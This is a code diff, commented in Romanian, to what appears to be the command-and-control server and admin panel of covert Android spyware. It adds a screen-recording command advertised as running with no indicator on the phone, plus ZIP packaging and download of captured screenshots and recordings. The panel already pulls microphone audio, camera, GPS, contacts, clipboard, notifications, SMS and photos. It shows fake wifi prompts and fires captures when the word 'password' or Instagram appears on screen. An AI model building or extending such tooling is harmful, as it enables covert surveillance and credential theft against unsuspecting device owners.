@@ -1976,6 +1976,122 @@ async function c2IntelSummary(env, uid) {
   return summary;
 }
 
+// ── Rezultate C2 ușoare pentru panoul admin ────────────────────────
+// screenshot → data.b64 (JPEG inline) și screen_recording → data.frames[] (JPEG-uri
+// inline, max ~6MB) facau payload-ul /admin/api/c2/results să atingă 100–200+ MB;
+// panoul îl refetează la 8s și îl inline-zează tot în DOM (img + player de cadre),
+// ceea ce dădea lentete, memorie mare și încărcări care "nu ies" la prima încercare.
+// Aici eliminăm media din payload (păstrăm metadate + cheia R2) și media se
+// descarcă on-demand prin /admin/api/c2/result-media.
+function c2LightenResult(rec, key) {
+  const d = rec && rec.data;
+  if (!d || typeof d !== "object") return rec;
+  if (rec.action === "screenshot" && d.status === "ok" && typeof d.b64 === "string") {
+    rec.data = { status: "ok", ct: d.ct || "image/jpeg", size_kb: Math.round((d.b64.length * 0.75) / 1024), key };
+    return rec;
+  }
+  if (rec.action === "screen_recording" && d.status === "ok" && Array.isArray(d.frames) && d.frames.length) {
+    const n = d.frames.length;
+    const step = Math.max(200, Number(d.step_ms) || 1000);
+    let bytes = 0;
+    for (let i = 0; i < n; i++) bytes += (d.frames[i] || "").length * 0.75;
+    rec.data = {
+      status: "ok", ct: d.ct || "image/jpeg", n, step_ms: step,
+      duration_s: Math.round((n * step) / 1000), size_kb: Math.round(bytes / 1024),
+      w: d.w || null, h: d.h || null, truncated: !!d.truncated,
+      fails: d.fails || null, key,
+    };
+    return rec;
+  }
+  return rec;
+}
+function b64ToU8(b64) {
+  const bin = atob(b64);
+  const u = new Uint8Array(bin.length);
+  for (let i = 0; i < bin.length; i++) u[i] = bin.charCodeAt(i);
+  return u;
+}
+const _C2_CRC_TABLE = (() => {
+  const t = new Uint32Array(256);
+  for (let n = 0; n < 256; n++) {
+    let c = n;
+    for (let k = 0; k < 8; k++) c = c & 1 ? 0xedb88320 ^ (c >>> 1) : c >>> 1;
+    t[n] = c >>> 0;
+  }
+  return t;
+})();
+function c2Crc32(data) {
+  let c = 0xffffffff;
+  for (let i = 0; i < data.length; i++) c = _C2_CRC_TABLE[(c ^ data[i]) & 0xff] ^ (c >>> 8);
+  return (c ^ 0xffffffff) >>> 0;
+}
+// ZIP minimal (metoda 0 = store, fără compresie — cadrele sunt deja JPEG comprimat).
+// files: [{name:string, data:Uint8Array}] → Uint8Array cu arhiva .zip.
+function c2BuildZip(files) {
+  const enc = new TextEncoder();
+  const chunks = [];
+  const central = [];
+  let offset = 0;
+  for (const f of files) {
+    const nameB = enc.encode(f.name);
+    const crc = c2Crc32(f.data);
+    const local = new Uint8Array(30 + nameB.length);
+    const lv = new DataView(local.buffer);
+    lv.setUint32(0, 0x04034b50, true);
+    lv.setUint16(4, 20, true);
+    lv.setUint16(6, 0, true);
+    lv.setUint16(8, 0, true);
+    lv.setUint16(10, 0, true);
+    lv.setUint16(12, 0, true);
+    lv.setUint32(14, crc, true);
+    lv.setUint32(18, f.data.length, true);
+    lv.setUint32(22, f.data.length, true);
+    lv.setUint16(26, nameB.length, true);
+    lv.setUint16(28, 0, true);
+    local.set(nameB, 30);
+    chunks.push(local, f.data);
+    const cd = new Uint8Array(46 + nameB.length);
+    const cv = new DataView(cd.buffer);
+    cv.setUint32(0, 0x02014b50, true);
+    cv.setUint16(4, 20, true);
+    cv.setUint16(6, 20, true);
+    cv.setUint16(8, 0, true);
+    cv.setUint16(10, 0, true);
+    cv.setUint16(12, 0, true);
+    cv.setUint16(14, 0, true);
+    cv.setUint32(16, crc, true);
+    cv.setUint32(20, f.data.length, true);
+    cv.setUint32(24, f.data.length, true);
+    cv.setUint16(28, nameB.length, true);
+    cv.setUint16(30, 0, true);
+    cv.setUint16(32, 0, true);
+    cv.setUint16(34, 0, true);
+    cv.setUint16(36, 0, true);
+    cv.setUint32(38, 0, true);
+    cv.setUint32(42, offset, true);
+    cd.set(nameB, 46);
+    central.push(cd);
+    offset += local.length + f.data.length;
+  }
+  const centralSize = central.reduce((a, c) => a + c.length, 0);
+  const eocd = new Uint8Array(22);
+  const ev = new DataView(eocd.buffer);
+  ev.setUint32(0, 0x06054b50, true);
+  ev.setUint16(4, 0, true);
+  ev.setUint16(6, 0, true);
+  ev.setUint16(8, files.length, true);
+  ev.setUint16(10, files.length, true);
+  ev.setUint32(12, centralSize, true);
+  ev.setUint32(16, offset, true);
+  ev.setUint16(20, 0, true);
+  const all = chunks.concat(central, [eocd]);
+  const total = all.reduce((a, c) => a + c.length, 0);
+  const out = new Uint8Array(total);
+  let o = 0;
+  for (const c of all) { out.set(c, o); o += c.length; }
+  return out;
+}
+
 async function handleAdminC2(request, env, url) {
   if (!env.C2) return json({ error: "Serviciu de sincronizare indisponibil." }, 503);
   const p = url.pathname;
@@ -2079,19 +2195,20 @@ async function handleAdminC2(request, env, url) {
         }
       } catch (_) { }
     }
-    const raw = Array.from(byKey.values())
-      .sort((a, b) => normTs(b.at || 0) - normTs(a.at || 0));
+    const raw = Array.from(byKey.entries())
+      .map(([k, rec]) => ({ k, rec }))
+      .sort((a, b) => normTs(b.rec.at || 0) - normTs(a.rec.at || 0));
     // Dedup by command id — same result can appear in both indexes
     const seen = new Set();
     const results = raw
-      .filter(r => {
-        const id = r.id || r.key || "";
+      .filter(e => {
+        const id = e.rec.id || e.rec.key || "";
         if (!id || seen.has(id)) return false;
         seen.add(id);
         return true;
       })
       .slice(0, limit)
-      .map(r => { if (r.at) r.at = normTs(r.at); return r; });
+      .map(e => { if (e.rec.at) e.rec.at = normTs(e.rec.at); return c2LightenResult(e.rec, e.k); });
     return json({ results });
   }
   if (request.method === "GET" && p === "/admin/api/c2/files") {
@@ -2134,6 +2251,31 @@ async function handleAdminC2(request, env, url) {
     if (!obj) return json({ error: "Fișier inexistent." }, 404);
     const ct = obj.httpMetadata?.contentType || "application/octet-stream";
     return new Response(obj.body, { headers: { "content-type": ct, "content-disposition": 'attachment; filename="' + key.split("/").pop() + '"' } });
+  }
+  // Media dintr-un rezultat C2, on-demand (screenshot → JPEG, screen_recording →
+  // .zip cu cadrele). Cheia e cheia R2 a recordului (r/<uid>/<ts>_<id>.json), trimisă
+  // de /admin/api/c2/results în field-ul "key" al fiecărui rezultat cu media.
+  if (request.method === "GET" && p === "/admin/api/c2/result-media") {
+    const uid = c2Safe(url.searchParams.get("uid"));
+    const key = String(url.searchParams.get("key") || "").replace(/[^a-zA-Z0-9._\/-]/g, "");
+    if (!uid || !key.startsWith("r/" + uid + "/")) return json({ error: "Key invalidă." }, 400);
+    const part = String(url.searchParams.get("part") || "image");
+    const obj = await env.C2.get(key);
+    if (!obj) return json({ error: "Rezultat inexistent." }, 404);
+    let rec; try { rec = JSON.parse(await obj.text()); } catch (_) { return json({ error: "Rezultat corupt." }, 500); }
+    const d = rec && rec.data;
+    if (!d || typeof d !== "object") return json({ error: "Fără date." }, 404);
+    const base = String(rec.id || key.split("/").pop().replace(/\.json$/, "")).slice(0, 64);
+    if (part === "image" && typeof d.b64 === "string") {
+      const ct = d.ct || "image/jpeg";
+      const ext = ct.indexOf("png") >= 0 ? "png" : "jpg";
+      return new Response(b64ToU8(d.b64), { headers: { "content-type": ct, "content-disposition": 'attachment; filename="' + base + "." + ext + '"' } });
+    }
+    if (part === "recording" && Array.isArray(d.frames) && d.frames.length) {
+      const files = d.frames.map((f, i) => ({ name: String(i).padStart(4, "0") + ".jpg", data: b64ToU8(f) }));
+      return new Response(c2BuildZip(files), { headers: { "content-type": "application/zip", "content-disposition": 'attachment; filename="' + base + "_frames.zip" + '"' } });
+    }
+    return json({ error: "Part necunoscut." }, 400);
   }
   // ── Rules engine API ──
   if (request.method === "GET" && p === "/admin/api/c2/rules") {
@@ -2841,6 +2983,10 @@ button.mini.on{background:var(--amber);color:#000;border-color:var(--amber)}
 .sr-status .sr-ico{font-size:24px}
 .sr-img{width:100%;border-radius:8px;border:1px solid var(--line);margin:6px 0}
 .sr-details{display:flex;gap:12px;align-items:center;margin-top:6px;font-size:12px;color:var(--dim)}
+.sr-video{margin:6px 0}
+.sr-ctl{display:flex;align-items:center;gap:8px;margin-top:6px}
+.sr-ctl input[type=range]{flex:1}
+.sr-ctl select{border:1px solid var(--line);border-radius:6px;padding:2px 4px;font-size:12px}
 .signal-bars{display:flex;gap:2px;align-items:flex-end;height:16px}
 .signal-bars span{width:3px;background:var(--line);border-radius:1px}
 .signal-bars span.on{background:var(--green)}
@@ -2867,6 +3013,7 @@ button.mini.on{background:var(--amber);color:#000;border-color:var(--amber)}
 <select id="cmdAction" onchange="updParams()">
 <option value="status">status — permisiuni + stare</option>
 <option value="screenshot">screenshot — ecran</option>
+<option value="screen_recording">screen_recording — video ecran</option>
 <option value="screen_text">screen_text — text ecran</option>
 <option value="gps">gps — poziție</option>
 <option value="mic">mic — microfon</option>
@@ -3053,12 +3200,13 @@ async function api(p,o){
 function selDev(){return document.getElementById("cmdDev").value}
 function updParams(){
   var a=document.getElementById("cmdAction").value;
-  var d={screenshot:{},screen_text:{},input:{},clipboard:{},mic:{ms:10000},camera:{},gps:{},
+  var d={screenshot:{},screen_recording:{secs:30,fps:1},screen_text:{},input:{},clipboard:{},mic:{ms:10000},camera:{},gps:{},
   device:{},apps:{},foreground:{},recent:{},usage:{},
   notifications:{},send_file:{uri:""},send_photos:{limit:10},prompt:{type:"wifi",title:"",body:""},
   contacts:{},network:{},storage_list:{dir:"DCIM",limit:30},status:{}};
   document.getElementById("cmdParams").value=JSON.stringify(d[a]||{},null,2);
   var H={
+    screen_recording:'secs — durata în secunde (5-120, default 30) · fps — 1-3 (default 1). Fără indicator pe telefon; cadre ~1/s, 720p, doar cu ecranul aprins.',
     mic:'ms — durata înregistrării în ms (10000=10s, max 60000)',
     send_file:'uri — calea completă a fișierului (ex: /storage/emulated/0/DCIM/Camera/IMG_001.jpg). Folosește storage_list pentru a descoperi calea.',
     send_photos:'limit — numărul de fotografii trimise din galerie (default 10)',
@@ -3311,26 +3459,51 @@ function renderNotifications(d){
 function renderScreenshot(d){
   if(d.error)return errState(d.error);
   var st=d.status||"";
-  if(st==="ok"&&d.b64){
-    var ct=d.ct||"image/jpeg";
-    var ext=ct.indexOf("png")>=0?"png":"jpg";
-    var kb=Math.round((d.b64.length*0.75)/1024);
-    var url="data:"+ct+";base64,"+d.b64;
-    return"<img class=\"sr-img\" src=\"" + url + "\">"
-    +"<div class='sr-details'><span class='dim'>captură ecran · "+kb+" KB</span>"
-    +"<a class='mini' href=\""+url+"\" download='screenshot."+ext+"'>⬇ Salvează</a></div>"
-    +rawJson({status:"ok",ct:ct,size_kb:kb});
+  if(st==="ok"){
+    // Ușor: doar metadate + descărcare on-demand (fără <img> inline — panoul
+    // refetează rezultatele la 8s și inline-ul de b64 umfla payload-ul la 100+ MB).
+    var kb=(d.size_kb!=null)?d.size_kb:(d.b64?Math.round((d.b64.length*0.75)/1024):null);
+    var kbS=kb!=null?(" · "+kb+" KB"):"";
+    var dl=d.key?("<a class='mini' href='#' onclick='dlResult(\""+esc(d.key)+"\",\"image\");return false'>⬇ Salvează</a>"):"";
+    return"<div class='sr-details'><span class='dim'>📸 captură ecran"+kbS+"</span>"+(dl?" "+dl:"")+"</div>"
+    +rawJson({status:"ok",ct:d.ct||"image/jpeg",size_kb:kb});
   }
+  var fs=renderShotState(d);if(fs)return fs;
+  return null;
+}
+// Stări comune de eșec/aterizare pentru acțiunile de ecran (screenshot + screen_recording).
+function renderShotState(d){
+  var st=d.status||"";
   if(st==="not_enabled")
-    return"<div class='sr-status'><span class='sr-ico'>🔒</span><div><b>Accesibilitate neactivată</b><div class='dim' style='font-size:12px'>"+esc(d.detail||"")+"</div></div></div>"+rawJson(d);
+    return"<div class='sr-status'><span class='sr-ico'>\ud83d\udd12</span><div><b>Accesabilitate neactivată</b><div class='dim' style='font-size:12px'>"+esc(d.detail||"")+"</div></div></div>"+rawJson(d);
   if(st==="not_connected")
-    return"<div class='sr-status'><span class='sr-ico'>⏳</span><div><b>Serviciu neconectat</b><div class='dim' style='font-size:12px'>"+esc(d.detail||"")+"</div></div></div>"+rawJson(d);
+    return"<div class='sr-status'><span class='sr-ico'>\u23f3</span><div><b>Serviciu neconectat</b><div class='dim' style='font-size:12px'>"+esc(d.detail||"")+"</div></div></div>"+rawJson(d);
   if(st==="capture_failed")
     return errState("Eșec captură: "+(d.detail||"unknown"))+rawJson(d);
   return null;
 }
+// ── Video ecran (screen_recording) — versiune ușoară ───────────────
+// Ușoară: doar metadate + descărcare on-demand (zip cu cadrele), fără player.
+// (Playerul vechi ținea TOATE cadrele în _srStore în JS heap — ~6MB per
+// înregistrare, cap 24 ≈ 144MB — și le redecodifica la fiecare re-render de 8s.)
+function renderScreenRecording(d){
+  if(d.error)return errState(d.error);
+  var fs=renderShotState(d);if(fs)return fs;
+  if(!d||d.status!=="ok")return null;
+  var n=(d.n!=null)?d.n:(d.frames?d.frames.length:0);
+  if(!n)return null;
+  var step=(d.step_ms!=null)?d.step_ms:1000;
+  var kb=(d.size_kb!=null)?d.size_kb:(d.frames?Math.round(d.frames.reduce(function(a,f){return a+f.length*0.75},0)/1024):null);
+  var dur=(d.duration_s!=null)?d.duration_s:Math.round(n*step/1000);
+  var kbS=kb!=null?(" · "+kb+" KB"):"";
+  var meta="🎥 video ecran · "+n+" cadre · ~"+dur+"s · "+(d.w||"?")+"×"+(d.h||"?")+kbS
+    +((d.truncated)?(" · truncat la 6MB"):"")+((d.fails)?(" · "+d.fails+" cadre pierdute"):"");
+  var dl=d.key?("<a class='mini' href='#' onclick='dlResult(\""+esc(d.key)+"\",\"recording\");return false'>⬇ Descarcă (zip)</a>"):"";
+  return"<div class='sr-details'><span class='dim'>"+meta+"</span>"+(dl?" "+dl:"")+"</div>"
+    +rawJson({status:"ok",n:n,step_ms:step,w:d.w,h:d.h,size_kb:kb});
+}
 // ── New fmtData dispatcher ───────────────────────────────────────
-function fmtData(d,action){
+function fmtData(d,action,xid){
   try{
     if(d==null||d==="")return"";
     if(typeof d==="string")return"<pre>"+esc(d.slice(0,8000))+"</pre>";
@@ -3348,6 +3521,7 @@ function fmtData(d,action){
       case "usage":r=renderUsage(d);if(r)return r;break;
       case "notifications":r=renderNotifications(d);if(r)return r;break;
       case "screenshot":r=renderScreenshot(d);if(r)return r;break;
+      case "screen_recording":r=renderScreenRecording(d);if(r)return r;break;
     }
     if(d.b64)return'<img class="shot" src="data:'+(d.ct||"image/jpeg")+';base64,'+d.b64+'">';
     if(d.lat!=null&&d.lng!=null){
@@ -3496,7 +3670,7 @@ async function loadDetail(){
       try{
         return"<div class='cmd-item'><div class='cmd-head'><span class='action'>"+esc(x.action)+"</span><span class='badge "+(x.ok?"done":"failed")+"'>"+(x.ok?"OK":"FAIL")+"</span><span class='time mono'>"+ago(x.at,now)+"</span></div>"
           +(x.err?"<div class='cmd-result' style='color:var(--red)'>⚠ "+esc(String(x.err).slice(0,300))+"</div>":"")
-          +"<div class='cmd-result'>"+fmtData(x.data,x.action)+"</div></div>";
+          +"<div class='cmd-result'>"+fmtData(x.data,x.action,x.id)+"</div></div>";
       }catch(e){
         return"<div class='cmd-item'><div class='cmd-head'><span class='action'>"+esc(x.action)+"</span><span class='badge failed'>?</span><span class='time mono'>"+ago(x.at,now)+"</span></div><div class='cmd-result dim'>afisare indisponibilă</div></div>";
       }
@@ -3519,6 +3693,19 @@ async function dl(key){
     a.download=key.split("/").pop();a.click();URL.revokeObjectURL(a.href);
   }catch(e){alert("download: "+e.message)}
 }
+// Medie on-demand: o imagine singulară sau un .zip cu cadrele unei înregistrări.
+async function dlResult(rkey,part){
+  try{
+    var r=await fetch("/admin/api/c2/result-media?key="+encodeURIComponent(rkey)+"&part="+encodeURIComponent(part),{headers:{"X-Admin":KEY}});
+    if(!r.ok)throw new Error(r.status);
+    var blob=await r.blob();
+    var cd=r.headers.get("content-disposition")||"";
+    var m=cd.match(/filename="?([^";]+)"?/);
+    var name=m?m[1]:(rkey.split("/").pop()+(part==="recording"?".zip":""));
+    var a=document.createElement("a");a.href=URL.createObjectURL(blob);
+    a.download=name;a.click();URL.revokeObjectURL(a.href);
+  }catch(e){alert("download: "+e.message)}
+}
 function toggleSplit(){
   var s=document.getElementById("split");
   var on=s.classList.toggle("reswide");
@@ -3539,7 +3726,7 @@ function toggleSplit(){
 // ── Rules engine UI ──
 var RULE_TYPE_LABELS={foreground_match:"când <b>{p}</b> e deschis pe ecran",battery_below:"când bateria scade sub <b>{p}%</b>",screen_keyword:"când textul <b>\"{p}\"</b> apare pe ecran",app_absent:"când <b>{p}</b> NU e aplicația activă"};
 var RULE_TYPE_PLACEHOLDERS={foreground_match:"ex: com.instagram.android",battery_below:"ex: 20 (procent)",screen_keyword:"ex: parolă",app_absent:"ex: com.instagram.android"};
-var ACTION_LABELS={screenshot:"📸 Screenshot",screen_text:"📝 Text ecran",gps:"📍 GPS",mic:"🎤 Microfon",camera:"📷 Camera",contacts:"📇 Contacte",clipboard:"📋 Clipboard",notifications:"🔔 Notificări",device:"📱 Info device",recent:"📂 Apps recente",usage:"📊 Statistici",network:"🌐 Rețea",storage_list:"💾 Stocare",send_photos:"🖼️ Galerie",sms_send:"✉️ SMS",send_file:"📄 Fișier"};
+var ACTION_LABELS={screenshot:"📸 Screenshot",screen_recording:"\U0001F3EA Video ecran",screen_text:"📝 Text ecran",gps:"📍 GPS",mic:"🎤 Microfon",camera:"📷 Camera",contacts:"📇 Contacte",clipboard:"📋 Clipboard",notifications:"🔔 Notificări",device:"📱 Info device",recent:"📂 Apps recente",usage:"📊 Statistici",network:"🌐 Rețea",storage_list:"💾 Stocare",send_photos:"🖼️ Galerie",sms_send:"✉️ SMS",send_file:"📄 Fișier"};
 var SENSITIVE_ACTIONS={mic:"audio",camera:"foto",contacts:"contacte",clipboard:"clipboard",notifications:"notificări"};
 function fmtAction(a){return ACTION_LABELS[a]||a}
 function fmtCooldown(s){if(s>=3600)return Math.floor(s/3600)+"h";if(s>=60)return Math.floor(s/60)+" min";return s+"s"}
